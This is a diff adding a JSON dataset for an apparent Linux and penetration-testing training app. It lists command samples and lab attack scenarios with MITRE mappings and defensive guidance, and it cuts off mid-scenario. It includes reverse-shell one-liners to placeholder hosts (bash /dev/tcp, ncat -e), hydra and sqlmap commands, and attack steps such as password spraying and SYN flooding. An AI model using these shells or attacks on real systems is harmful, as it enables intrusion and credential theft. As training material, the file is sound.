@@ -1,0 +1,1931 @@
+{
+ "commandCount": 515,
+ "categories": [
+  {
+   "id": "file-directory-navigation",
+   "title": "File & Directory Navigation",
+   "count": 25,
+   "samples": [
+    {
+     "cmd": "ls",
+     "desc": "List files in current directory"
+    },
+    {
+     "cmd": "ls -l",
+     "desc": "Long format (permissions, owner, size, date)"
+    },
+    {
+     "cmd": "ls -la",
+     "desc": "Long format + hidden files (dotfiles)"
+    },
+    {
+     "cmd": "ls -lh",
+     "desc": "Long format with human-readable sizes (KB, MB, GB)"
+    }
+   ]
+  },
+  {
+   "id": "file-operations",
+   "title": "File Operations",
+   "count": 47,
+   "samples": [
+    {
+     "cmd": "touch file.txt",
+     "desc": "Create empty file / update timestamp"
+    },
+    {
+     "cmd": "touch file1 file2 file3",
+     "desc": "Create multiple files"
+    },
+    {
+     "cmd": "cat file.txt",
+     "desc": "Display entire file contents"
+    },
+    {
+     "cmd": "cat file1 file2",
+     "desc": "Concatenate and display multiple files"
+    }
+   ]
+  },
+  {
+   "id": "text-editors",
+   "title": "Text Editors",
+   "count": 6,
+   "samples": [
+    {
+     "cmd": "nano file.txt",
+     "desc": "Open in nano editor (easy for beginners)"
+    },
+    {
+     "cmd": "vim file.txt",
+     "desc": "Open in vim (advanced)"
+    },
+    {
+     "cmd": "vi file.txt",
+     "desc": "Open in vi (older version)"
+    },
+    {
+     "cmd": "gedit file.txt",
+     "desc": "GUI text editor (if desktop installed)"
+    }
+   ]
+  },
+  {
+   "id": "search-filter",
+   "title": "Search & Filter",
+   "count": 50,
+   "samples": [
+    {
+     "cmd": "grep \"pattern\" file.txt",
+     "desc": "Search for pattern in file"
+    },
+    {
+     "cmd": "grep -i \"pattern\" file.txt",
+     "desc": "Case-insensitive search"
+    },
+    {
+     "cmd": "grep -r \"pattern\" /path/",
+     "desc": "Recursive search in directory"
+    },
+    {
+     "cmd": "grep -n \"pattern\" file.txt",
+     "desc": "Show line numbers"
+    }
+   ]
+  },
+  {
+   "id": "permissions-ownership",
+   "title": "Permissions & Ownership",
+   "count": 21,
+   "samples": [
+    {
+     "cmd": "chmod 755 file.txt",
+     "desc": "rwxr-xr-x (owner: rwx, group: r-x, others: r-x)"
+    },
+    {
+     "cmd": "chmod 644 file.txt",
+     "desc": "rw-r--r-- (common for web files)"
+    },
+    {
+     "cmd": "chmod 600 file.txt",
+     "desc": "rw------- (private file)"
+    },
+    {
+     "cmd": "chmod +x script.sh",
+     "desc": "Add execute permission for all"
+    }
+   ]
+  },
+  {
+   "id": "user-group-management",
+   "title": "User & Group Management",
+   "count": 30,
+   "samples": [
+    {
+     "cmd": "whoami",
+     "desc": "Show current username"
+    },
+    {
+     "cmd": "whois",
+     "desc": "Show details about an IP"
+    },
+    {
+     "cmd": "id",
+     "desc": "Show UID, GID, groups"
+    },
+    {
+     "cmd": "id username",
+     "desc": "Show info for specific user"
+    }
+   ]
+  },
+  {
+   "id": "process-management",
+   "title": "Process Management",
+   "count": 28,
+   "samples": [
+    {
+     "cmd": "ps",
+     "desc": "Show current shell processes"
+    },
+    {
+     "cmd": "ps aux",
+     "desc": "Show all processes (BSD style)"
+    },
+    {
+     "cmd": "ps -ef",
+     "desc": "Show all processes (System V style)"
+    },
+    {
+     "cmd": "ps aux | grep apache",
+     "desc": "Find Apache processes"
+    }
+   ]
+  },
+  {
+   "id": "networking",
+   "title": "Networking",
+   "count": 41,
+   "samples": [
+    {
+     "cmd": "ip a",
+     "desc": "Show all interfaces and IPs"
+    },
+    {
+     "cmd": "ip addr show",
+     "desc": "Same as above"
+    },
+    {
+     "cmd": "ip link show",
+     "desc": "Show link-layer info"
+    },
+    {
+     "cmd": "ip route",
+     "desc": "Show routing table"
+    }
+   ]
+  },
+  {
+   "id": "package-management",
+   "title": "Package Management",
+   "count": 25,
+   "samples": [
+    {
+     "cmd": "sudo apt update",
+     "desc": "Update package lists"
+    },
+    {
+     "cmd": "sudo apt upgrade -y",
+     "desc": "Upgrade installed packages"
+    },
+    {
+     "cmd": "sudo apt full-upgrade",
+     "desc": "Upgrade with dependency changes"
+    },
+    {
+     "cmd": "sudo apt install package",
+     "desc": "Install package"
+    }
+   ]
+  },
+  {
+   "id": "archives-compression",
+   "title": "Archives & Compression",
+   "count": 16,
+   "samples": [
+    {
+     "cmd": "tar -cvf archive.tar dir/",
+     "desc": "Create tar archive"
+    },
+    {
+     "cmd": "tar -xvf archive.tar",
+     "desc": "Extract tar archive"
+    },
+    {
+     "cmd": "tar -czvf archive.tar.gz dir/",
+     "desc": "Create gzipped tar"
+    },
+    {
+     "cmd": "tar -xzvf archive.tar.gz",
+     "desc": "Extract gzipped tar"
+    }
+   ]
+  },
+  {
+   "id": "disk-storage",
+   "title": "Disk & Storage",
+   "count": 10,
+   "samples": [
+    {
+     "cmd": "df -h",
+     "desc": "Disk free (human-readable)"
+    },
+    {
+     "cmd": "df -i",
+     "desc": "Inode usage"
+    },
+    {
+     "cmd": "du -sh directory/",
+     "desc": "Directory size summary"
+    },
+    {
+     "cmd": "du -h --max-depth=1",
+     "desc": "Size of each subdirectory"
+    }
+   ]
+  },
+  {
+   "id": "system-information",
+   "title": "System Information",
+   "count": 20,
+   "samples": [
+    {
+     "cmd": "uname -a",
+     "desc": "Kernel and system info"
+    },
+    {
+     "cmd": "uname -r",
+     "desc": "Kernel version only"
+    },
+    {
+     "cmd": "hostname",
+     "desc": "Show hostname"
+    },
+    {
+     "cmd": "hostnamectl",
+     "desc": "Detailed hostname info"
+    }
+   ]
+  },
+  {
+   "id": "service-management-systemd",
+   "title": "Service Management (systemd)",
+   "count": 13,
+   "samples": [
+    {
+     "cmd": "systemctl status apache2",
+     "desc": "Check service status"
+    },
+    {
+     "cmd": "sudo systemctl start apache2",
+     "desc": "Start service"
+    },
+    {
+     "cmd": "sudo systemctl stop apache2",
+     "desc": "Stop service"
+    },
+    {
+     "cmd": "sudo systemctl restart apache2",
+     "desc": "Restart service"
+    }
+   ]
+  },
+  {
+   "id": "monitoring-logs",
+   "title": "Monitoring & Logs",
+   "count": 11,
+   "samples": [
+    {
+     "cmd": "tail -f /var/log/syslog",
+     "desc": "Follow system log"
+    },
+    {
+     "cmd": "tail -f /var/log/auth.log",
+     "desc": "Follow auth log"
+    },
+    {
+     "cmd": "tail -f /var/log/apache2/access.log",
+     "desc": "Follow Apache access"
+    },
+    {
+     "cmd": "tail -f /var/log/apache2/error.log",
+     "desc": "Follow Apache errors"
+    }
+   ]
+  },
+  {
+   "id": "firewall-ufw-iptables",
+   "title": "Firewall (ufw & iptables)",
+   "count": 13,
+   "samples": [
+    {
+     "cmd": "sudo ufw status",
+     "desc": "Show firewall status"
+    },
+    {
+     "cmd": "sudo ufw enable",
+     "desc": "Enable firewall"
+    },
+    {
+     "cmd": "sudo ufw disable",
+     "desc": "Disable firewall"
+    },
+    {
+     "cmd": "sudo ufw allow 22/tcp",
+     "desc": "Allow SSH"
+    }
+   ]
+  },
+  {
+   "id": "kernel-sysctl",
+   "title": "Kernel & Sysctl",
+   "count": 7,
+   "samples": [
+    {
+     "cmd": "sysctl -a",
+     "desc": "Show all kernel parameters"
+    },
+    {
+     "cmd": "sysctl net.ipv4.tcp_syncookies",
+     "desc": "Check SYN cookies setting"
+    },
+    {
+     "cmd": "sudo sysctl -w net.ipv4.tcp_syncookies=0",
+     "desc": "Disable (lab only)"
+    },
+    {
+     "cmd": "sudo sysctl -w net.ipv4.tcp_syncookies=1",
+     "desc": "Enable"
+    }
+   ]
+  },
+  {
+   "id": "cyber-security-tools-kali",
+   "title": "Cyber Security Tools (Kali)",
+   "count": 15,
+   "samples": [
+    {
+     "cmd": "nmap target",
+     "desc": "Port scan"
+    },
+    {
+     "cmd": "nmap -A -p- target",
+     "desc": "Aggressive full scan"
+    },
+    {
+     "cmd": "sqlmap -u \"url?id=1\" --dbs",
+     "desc": "SQL injection"
+    },
+    {
+     "cmd": "hydra -L users -P pass ssh://target",
+     "desc": "SSH brute force"
+    }
+   ]
+  },
+  {
+   "id": "pipes-redirection-operators",
+   "title": "Pipes, Redirection & Operators",
+   "count": 14,
+   "samples": [
+    {
+     "cmd": "command > file.txt",
+     "desc": "Redirect stdout to file (overwrite)"
+    },
+    {
+     "cmd": "command >> file.txt",
+     "desc": "Redirect stdout to file (append)"
+    },
+    {
+     "cmd": "command 2> error.txt",
+     "desc": "Redirect stderr to file"
+    },
+    {
+     "cmd": "command 2>&1",
+     "desc": "Redirect stderr to stdout"
+    }
+   ]
+  },
+  {
+   "id": "shortcuts-tips",
+   "title": "Shortcuts & Tips",
+   "count": 28,
+   "samples": [
+    {
+     "cmd": "Ctrl+C",
+     "desc": "Kill current process"
+    },
+    {
+     "cmd": "Ctrl+Z",
+     "desc": "Suspend current process"
+    },
+    {
+     "cmd": "Ctrl+D",
+     "desc": "End of input / logout"
+    },
+    {
+     "cmd": "Ctrl+L",
+     "desc": "Clear screen"
+    }
+   ]
+  },
+  {
+   "id": "virtualbox-management",
+   "title": "VirtualBox Management",
+   "count": 11,
+   "samples": [
+    {
+     "cmd": "VBoxManage list vms",
+     "desc": "List all VMs"
+    },
+    {
+     "cmd": "VBoxManage list runningvms",
+     "desc": "List running VMs"
+    },
+    {
+     "cmd": "VBoxManage startvm \"Kali\"",
+     "desc": "Start VM (GUI)"
+    },
+    {
+     "cmd": "VBoxManage startvm \"Kali\" --type headless",
+     "desc": "Start headless"
+    }
+   ]
+  },
+  {
+   "id": "common-command-patterns",
+   "title": "Common Command Patterns",
+   "count": 11,
+   "samples": []
+  },
+  {
+   "id": "safety-reminders",
+   "title": "Safety Reminders",
+   "count": 13,
+   "samples": []
+  },
+  {
+   "id": "netcat-shells",
+   "title": "Netcat & Shells",
+   "count": 28,
+   "samples": [
+    {
+     "cmd": "nc {TARGET} {PORT}",
+     "desc": "Connect to a remote host and port"
+    },
+    {
+     "cmd": "nc -lvnp {LPORT}",
+     "desc": "Listen on a port (verbose, numeric, no DNS)"
+    },
+    {
+     "cmd": "nc -lvnp {LPORT} -k",
+     "desc": "Listener that stays open for multiple connections"
+    },
+    {
+     "cmd": "nc -u {TARGET} {PORT}",
+     "desc": "UDP mode — connect to a UDP service"
+    }
+   ]
+  },
+  {
+   "id": "reverse-shells",
+   "title": "Reverse Shell One-Liners",
+   "count": 18,
+   "samples": [
+    {
+     "cmd": "bash -c 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1'",
+     "desc": "Wrapped for use where only -c is available"
+    },
+    {
+     "cmd": "0<&196;exec 196<>/dev/tcp/{LHOST}/{LPORT}; sh <&196 >&196 2>&196",
+     "desc": "Bash reverse shell without -i flag (minimal environments)"
+    },
+    {
+     "cmd": "ncat {LHOST} {LPORT} -e /bin/bash",
+     "desc": "ncat reverse shell"
+    },
+    {
+     "cmd": "ncat --udp {LHOST} {LPORT} -e /bin/bash",
+     "desc": "ncat over UDP"
+    }
+   ]
+  },
+  {
+   "id": "tunneling-pivoting",
+   "title": "Tunneling & Pivoting",
+   "count": 14,
+   "samples": [
+    {
+     "cmd": "ssh -L {LPORT}:{TARGET}:{RPORT} {USER}@{PIVOT}",
+     "desc": "Forward local port to a target through a pivot"
+    },
+    {
+     "cmd": "ssh -L 3306:127.0.0.1:3306 {USER}@{PIVOT}",
+     "desc": "Access a MySQL server only reachable from the pivot"
+    },
+    {
+     "cmd": "ssh -D {LPORT} {USER}@{PIVOT}",
+     "desc": "Create a SOCKS5 proxy through the pivot"
+    },
+    {
+     "cmd": "ssh -D 1080 -N -f user@pivot",
+     "desc": "Background SOCKS proxy without a shell"
+    }
+   ]
+  }
+ ],
+ "scenarios": [
+  {
+   "id": "brute-force-ssh",
+   "title": "Brute Force SSH Credentials",
+   "subtitle": "Credential Access via Password Guessing",
+   "phase": "Exploitation",
+   "tactic": "Credential Access",
+   "technique": "T1110.001",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1110/001/",
+   "impact": {
+    "confidentiality": "high",
+    "integrity": "medium",
+    "availability": "none"
+   },
+   "difficulty": "beginner",
+   "time": "10-20 minutes",
+   "overview": [
+    "You have identified an SSH service running on a target host. The service permits password authentication (no key-based auth enforced) and does not implement rate limiting or account lockout. Your objective is to determine whether any account can be compromised through password guessing.",
+    "This mirrors a real-world finding: weak passwords combined with exposed password authentication is one of the most common initial access vectors."
+   ],
+   "prerequisites": [
+    "Network access to the target on TCP/22",
+    "A username or username list to test",
+    "A password wordlist (e.g., rockyou.txt)",
+    "Written authorization to test the target"
+   ],
+   "steps": [
+    {
+     "title": "Confirm SSH is exposed",
+     "rationale": "Before attempting authentication, verify the service is reachable."
+    },
+    {
+     "title": "Verify password authentication is enabled",
+     "rationale": "SSH can be configured to reject passwords entirely."
+    },
+    {
+     "title": "Enumerate valid usernames (optional)",
+     "rationale": "Reduces lockout risk; focuses the attack on real accounts."
+    },
+    {
+     "title": "Brute force with Hydra",
+     "rationale": "Hydra is fast, supports SSH natively, and has throttling controls."
+    },
+    {
+     "title": "Verify credentials",
+     "rationale": "Confirm the found password is valid and not expired."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Disable password authentication (PasswordAuthentication no)",
+     "Enforce key-based authentication only",
+     "Enable MFA for SSH access where feasible",
+     "Restrict SSH access by IP allowlist or VPN"
+    ],
+    "detection": [
+     "Monitor /var/log/auth.log for 'Failed password' patterns",
+     "Alert on >5 failed attempts from one source within 60 seconds",
+     "Detect use of known wordlist signatures in username/password attempts",
+     "Watch for rapid sequential connection attempts (netstat, ss)"
+    ],
+    "response": [
+     "Block offending source IPs at the firewall",
+     "Force password reset for any account targeted",
+     "Enable fail2ban or equivalent rate limiting immediately"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Brute Force",
+     "url": "https://attack.mitre.org/techniques/T1110/"
+    },
+    {
+     "title": "OWASP — Authentication Cheat Sheet",
+     "url": "https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html"
+    },
+    {
+     "title": "CIS Benchmark — SSH Hardening",
+     "url": "https://www.cisecurity.org/benchmark/ubuntu_linux"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "sql-injection-dump",
+   "title": "SQL Injection to Database Dump",
+   "subtitle": "Confidentiality Compromise via Unsanitized Input",
+   "phase": "Exploitation",
+   "tactic": "Initial Access",
+   "technique": "T1190",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1190/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "high",
+    "availability": "low"
+   },
+   "difficulty": "beginner",
+   "time": "20-40 minutes",
+   "overview": [
+    "You have discovered a web application that takes user input in a URL parameter (e.g., ?id=1) and returns data from a backend database. By manipulating the input, you can influence the SQL query that runs behind the scenes.",
+    "Objective: demonstrate the vulnerability, enumerate the database structure, and extract sensitive data — proving the impact to stakeholders.",
+    "This scenario uses DVWA (Damn Vulnerable Web Application) as the safe lab target. Never test against a system you do not own or lack written permission to test."
+   ],
+   "prerequisites": [
+    "Access to a lab target with a known SQLi vulnerability",
+    "sqlmap installed (apt install sqlmap)",
+    "Recommended: DVWA running locally or in an isolated VM",
+    "Written authorization"
+   ],
+   "steps": [
+    {
+     "title": "Manually confirm the vulnerability",
+     "rationale": "Prove the parameter is injectable before automating."
+    },
+    {
+     "title": "Run sqlmap detection",
+     "rationale": "Automated confirmation of the injection type."
+    },
+    {
+     "title": "Enumerate databases",
+     "rationale": "Discover what data stores exist on the server."
+    },
+    {
+     "title": "Enumerate tables in target database",
+     "rationale": "Identify where user credentials or PII may live."
+    },
+    {
+     "title": "Enumerate columns of interest",
+     "rationale": "Confirm what fields are exposed."
+    },
+    {
+     "title": "Dump credentials",
+     "rationale": "Demonstrate confidentiality impact — extract the target data."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Use parameterized queries / prepared statements — never string concatenation",
+     "Apply least-privilege database accounts (no DROP, no FILE)",
+     "Use an ORM with parameter binding",
+     "Enforce input validation and allowlisting"
+    ],
+    "detection": [
+     "WAF rules for common SQLi patterns (UNION, OR 1=1, sleep)",
+     "Application logs — errors leaking SQL fragments",
+     "Database query audit logs — abnormal query volume from one source",
+     "Alert on sqlmap User-Agent strings"
+    ],
+    "response": [
+     "Block source IP at WAF",
+     "Rotate all credentials potentially exposed",
+     "Patch the vulnerable endpoint immediately",
+     "Full audit of database access logs"
+    ]
+   },
+   "references": [
+    {
+     "title": "OWASP Top 10 — Injection",
+     "url": "https://owasp.org/Top10/A03_2021-Injection/"
+    },
+    {
+     "title": "sqlmap Documentation",
+     "url": "https://github.com/sqlmapproject/sqlmap/wiki"
+    },
+    {
+     "title": "PortSwigger SQLi Labs",
+     "url": "https://portswigger.net/web-security/sql-injection"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "password-hash-cracking",
+   "title": "Password Hash Identification and Cracking",
+   "subtitle": "From Dumped Hash to Plaintext Credential",
+   "phase": "Actions on Objectives",
+   "tactic": "Credential Access",
+   "technique": "T1110.002",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1110/002/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "high",
+    "availability": "none"
+   },
+   "difficulty": "intermediate",
+   "time": "15-60 minutes (depends on hash type)",
+   "overview": [
+    "You have extracted password hashes from a compromised system or database dump. Hashes alone are not credentials — they must be converted back to plaintext to be useful. This scenario teaches hash identification and cracking, and demonstrates why password storage policy matters.",
+    "You will practice with multiple hash types: MD5 (weak), NTLM (Windows), and bcrypt (strong). The differences in cracking time illustrate why modern systems must use slow, salted algorithms."
+   ],
+   "prerequisites": [
+    "A file containing password hashes (one per line)",
+    "hashcat or john installed",
+    "A wordlist (rockyou.txt recommended)",
+    "For NTLM: a Windows lab environment or known test hashes"
+   ],
+   "steps": [
+    {
+     "title": "Identify the hash type",
+     "rationale": "Wrong mode = wasted compute. Identify first."
+    },
+    {
+     "title": "Confirm with hashcat example hashes",
+     "rationale": "Cross-reference the format against hashcat's documentation."
+    },
+    {
+     "title": "Crack MD5 hashes (fast, weak)",
+     "rationale": "Demonstrate how quickly unsalted MD5 falls."
+    },
+    {
+     "title": "Show cracked results",
+     "rationale": "Extract only the recovered credentials."
+    },
+    {
+     "title": "Crack NTLM hashes (Windows)",
+     "rationale": "Realistic Windows credential scenario."
+    },
+    {
+     "title": "Crack bcrypt (slow, salted)",
+     "rationale": "Contrast — this takes orders of magnitude longer."
+    },
+    {
+     "title": "Rule-based cracking (mutation)",
+     "rationale": "Catch passwords with simple variations (P@ssw0rd)."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Never store passwords with MD5, SHA1, or unsalted SHA256",
+     "Use bcrypt, scrypt, or Argon2id with appropriate cost factors",
+     "Enforce password length (>12 chars) rather than complexity rules",
+     "Check passwords against breach corpora (HIBP API)",
+     "Deploy pepper — secret appended to hash, stored separately"
+    ],
+    "detection": [
+     "Monitor for credential dumps from database servers",
+     "Alert on high-volume reads from auth tables",
+     "Detect abnormal GPU/CPU utilization on endpoints (hashcat activity)",
+     "Watch for hashcat / john binaries on production hosts"
+    ],
+    "response": [
+     "Immediately rotate any credentials that may be exposed",
+     "Force password reset for affected accounts",
+     "Audit password storage policy across the org",
+     "Enable MFA to limit the value of any recovered credential"
+    ]
+   },
+   "references": [
+    {
+     "title": "OWASP Password Storage Cheat Sheet",
+     "url": "https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html"
+    },
+    {
+     "title": "hashcat Wiki — Example Hashes",
+     "url": "https://hashcat.net/wiki/doku.php?id=example_hashes"
+    },
+    {
+     "title": "MITRE ATT&CK — Brute Force: Password Cracking",
+     "url": "https://attack.mitre.org/techniques/T1110/002/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "ftp-anonymous-login",
+   "title": "FTP Anonymous Login",
+   "subtitle": "Misconfiguration Allowing Unauthenticated Access",
+   "phase": "Exploitation",
+   "tactic": "Initial Access",
+   "technique": "T1078.001",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1078/001/",
+   "impact": {
+    "confidentiality": "high",
+    "integrity": "medium",
+    "availability": "none"
+   },
+   "difficulty": "beginner",
+   "time": "5-10 minutes",
+   "overview": [
+    "You've identified an FTP service running on port 21. Many FTP servers — particularly older vsftpd, ProFTPD, or IIS FTP installations — are misconfigured to allow anonymous access. This grants read (sometimes write) access without any credentials.",
+    "Objective: confirm anonymous access, enumerate the exposed filesystem, and assess what data or attack surface is exposed."
+   ],
+   "prerequisites": [
+    "Network access to target on TCP/21",
+    "FTP client installed (built into most Linux distros)",
+    "Written authorization to test"
+   ],
+   "steps": [
+    {
+     "title": "Confirm FTP is exposed",
+     "rationale": "Verify the service is running and identify the software."
+    },
+    {
+     "title": "Connect anonymously",
+     "rationale": "Verify login and explore the exposed filesystem."
+    },
+    {
+     "title": "Enumerate accessible files",
+     "rationale": "Discover what data is exposed."
+    },
+    {
+     "title": "Test write access",
+     "rationale": "Write access to an FTP root can enable web shell upload if it maps to a web directory."
+    },
+    {
+     "title": "Download interesting files",
+     "rationale": "Extract any files that may contain sensitive information."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Disable anonymous FTP (anonymous_enable=NO in vsftpd.conf)",
+     "Use SFTP (SSH File Transfer) instead of plain FTP",
+     "Enforce strong authentication with per-user accounts",
+     "Restrict FTP root with chroot and least-privilege permissions",
+     "Set write permissions off by default"
+    ],
+    "detection": [
+     "Monitor FTP logs for 'anonymous' login attempts (/var/log/vsftpd.log)",
+     "Alert on successful anonymous logins outside maintenance windows",
+     "Detect high-volume directory listing requests",
+     "Watch for uploads to FTP root (potential web shell indicator)"
+    ],
+    "response": [
+     "Immediately disable anonymous access",
+     "Audit FTP root for unauthorized files",
+     "Rotate any credentials found in exposed config files",
+     "If write access was possible, scan for uploaded shells"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Valid Accounts: Default Accounts",
+     "url": "https://attack.mitre.org/techniques/T1078/001/"
+    },
+    {
+     "title": "vsftpd Configuration Reference",
+     "url": "https://security.appspot.com/vsftpd/vsftpd_conf.html"
+    },
+    {
+     "title": "CIS Benchmark — FTP Server Hardening",
+     "url": "https://www.cisecurity.org/benchmark/ubuntu_linux"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "syn-flood-dos",
+   "title": "SYN Flood Denial of Service",
+   "subtitle": "Availability Degradation via TCP Handshake Exhaustion",
+   "phase": "Actions on Objectives",
+   "tactic": "Impact",
+   "technique": "T1498.001",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1498/001/",
+   "impact": {
+    "confidentiality": "none",
+    "integrity": "none",
+    "availability": "critical"
+   },
+   "difficulty": "intermediate",
+   "time": "10-15 minutes (with lab VM)",
+   "overview": [
+    "A SYN flood exhausts the target's TCP connection table by sending SYN packets without completing the handshake. Legitimate clients can no longer connect. This scenario teaches the mechanism, the tooling, and — critically — the defensive measures.",
+    "⚠️  ETHICAL WARNING: Only run against a VM you own on an isolated lab network. Running this against any production or third-party system is illegal in most jurisdictions and constitutes a criminal act."
+   ],
+   "prerequisites": [
+    "Isolated lab network (host-only or internal-only adapter)",
+    "Target VM you own and can reboot",
+    "hping3 installed (apt install hping3)",
+    "Root or sudo (raw socket operations required)"
+   ],
+   "steps": [
+    {
+     "title": "Baseline the target",
+     "rationale": "Establish normal responsiveness before the test."
+    },
+    {
+     "title": "Launch a SYN flood",
+     "rationale": "Overwhelm the target's TCP connection table with half-open connections."
+    },
+    {
+     "title": "Observe degradation",
+     "rationale": "In another terminal, confirm the target is now unresponsive."
+    },
+    {
+     "title": "Stop and observe recovery",
+     "rationale": "Confirm the target recovers after the flood stops."
+    },
+    {
+     "title": "Verify SYN cookies defense",
+     "rationale": "SYN cookies are the primary mitigation — check if enabled."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Enable SYN cookies: net.ipv4.tcp_syncookies=1",
+     "Tune SYN backlog: net.ipv4.tcp_max_syn_backlog=2048 or higher",
+     "Reduce SYN-ACK retries: net.ipv4.tcp_synack_retries=2",
+     "Deploy a reverse proxy or load balancer with connection limits",
+     "Use cloud DDoS protection (Cloudflare, AWS Shield, Akamai)"
+    ],
+    "detection": [
+     "Monitor for high SYN packet rates from single sources",
+     "Alert on half-open connection count exceeding baseline",
+     "NetFlow/IPFIX analysis for abnormal TCP flag distributions",
+     "SIEM rule: SYN count > threshold in 10-second window"
+    ],
+    "response": [
+     "Enable SYN cookies immediately (sysctl -w)",
+     "Rate-limit offending source IPs at the perimeter firewall",
+     "Escalate to ISP or DDoS scrubbing provider if volumetric",
+     "Post-incident: baseline traffic patterns for future detection"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Network Denial of Service: Direct Network Flood",
+     "url": "https://attack.mitre.org/techniques/T1498/001/"
+    },
+    {
+     "title": "Cloudflare — SYN Flood Attack",
+     "url": "https://www.cloudflare.com/learning/ddos/syn-flood-ddos-attack/"
+    },
+    {
+     "title": "Linux Kernel SYN Cookies Documentation",
+     "url": "https://www.kernel.org/doc/Documentation/networking/ip-sysctl.txt"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "password-spraying",
+   "title": "Password Spraying Against Active Directory",
+   "subtitle": "Credential Access Without Triggering Lockouts",
+   "phase": "Exploitation",
+   "tactic": "Credential Access",
+   "technique": "T1110.003",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1110/003/",
+   "impact": {
+    "confidentiality": "high",
+    "integrity": "medium",
+    "availability": "none"
+   },
+   "difficulty": "intermediate",
+   "time": "20-45 minutes",
+   "overview": [
+    "Traditional brute force locks accounts after 3-5 failed attempts. Password spraying flips the model: instead of many passwords for one user, try ONE common password against MANY users. If lockout is set to 5 attempts, you stay well under the threshold.",
+    "This mirrors real-world attacks against enterprise AD environments where a single weak password (like 'Summer2024!') grants initial access."
+   ],
+   "prerequisites": [
+    "Active Directory lab (GOAD, DetectionLab, or manual Windows Server + clients)",
+    "A username list (from enumeration or OSINT)",
+    "A short list of common seasonal passwords",
+    "netexec (formerly crackmapexec) installed"
+   ],
+   "steps": [
+    {
+     "title": "Enumerate valid usernames",
+     "rationale": "Password spraying needs valid accounts — failed sprays against fake users waste time."
+    },
+    {
+     "title": "Check password policy",
+     "rationale": "Know the lockout threshold BEFORE spraying."
+    },
+    {
+     "title": "Spray one password across all users",
+     "rationale": "Stay under the lockout threshold — one attempt per user."
+    },
+    {
+     "title": "Spray a second password after cooldown",
+     "rationale": "Wait past the lockout reset window, then try the next candidate."
+    },
+    {
+     "title": "Confirm access with valid credentials",
+     "rationale": "Verify the found credentials grant real access."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Enforce MFA on all external-facing authentication",
+     "Check passwords against breach corpora (HIBP integration in AD)",
+     "Ban seasonal patterns ('Summer2024!', 'Winter2024!') via fine-grained password policy",
+     "Enforce long passphrases (16+ chars) over complexity rules",
+     "Disable legacy authentication protocols (NTLMv1, LM)"
+    ],
+    "detection": [
+     "Alert on many failed logins from a single source across DIFFERENT accounts",
+     "Detect logins with correct password but from an unusual source/location",
+     "Monitor for sequential authentication attempts within a short window",
+     "Honeypot accounts — any auth attempt triggers high-priority alert",
+     "Event ID 4625 (failed logon) aggregated by source IP"
+    ],
+    "response": [
+     "Immediately disable any compromised accounts",
+     "Force password reset for targeted user population",
+     "Block source IP at perimeter",
+     "Review authentication logs for the past 30 days — spraying is often preceded by enumeration"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Brute Force: Password Spraying",
+     "url": "https://attack.mitre.org/techniques/T1110/003/"
+    },
+    {
+     "title": "CISA — Password Spraying Guidance",
+     "url": "https://www.cisa.gov/news-events/alerts/2021/10/28/hunting-password-spraying-activity"
+    },
+    {
+     "title": "netexec Documentation",
+     "url": "https://www.netexec.wiki/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "web-directory-brute-force",
+   "title": "Web Directory Brute Force",
+   "subtitle": "Content Discovery for Hidden Attack Surface",
+   "phase": "Reconnaissance",
+   "tactic": "Discovery",
+   "technique": "T1083",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1083/",
+   "impact": {
+    "confidentiality": "medium",
+    "integrity": "none",
+    "availability": "none"
+   },
+   "difficulty": "beginner",
+   "time": "10-30 minutes (depending on wordlist)",
+   "overview": [
+    "Web applications often expose administrative panels, backup files, config files, and API endpoints that aren't linked from the main site. Brute forcing common paths reveals this hidden attack surface.",
+    "Objective: discover unlisted paths, identify admin panels, and locate exposed files that shouldn't be public."
+   ],
+   "prerequisites": [
+    "Target web application (lab: DVWA, Juice Shop, or a static site)",
+    "gobuster installed (apt install gobuster)",
+    "A wordlist — /usr/share/wordlists/dirb/common.txt is a good default"
+   ],
+   "steps": [
+    {
+     "title": "Confirm target is responding",
+     "rationale": "Baseline the response format — codes, size, headers."
+    },
+    {
+     "title": "Run gobuster with common wordlist",
+     "rationale": "Fast, low-noise discovery of common paths."
+    },
+    {
+     "title": "Scan with extensions",
+     "rationale": "Many hidden files have extensions (backup.php.bak, config.old)."
+    },
+    {
+     "title": "Fuzz API endpoints",
+     "rationale": "Modern apps have /api/* routes that are rarely linked."
+    },
+    {
+     "title": "Investigate findings",
+     "rationale": "Not every 200 is interesting — inspect and prioritize."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Disable directory listing (autoindex off in nginx/apache)",
+     "Remove backup files, .git, .env, and .svn from web roots",
+     "Use a WAF with rate limiting to slow brute force enumeration",
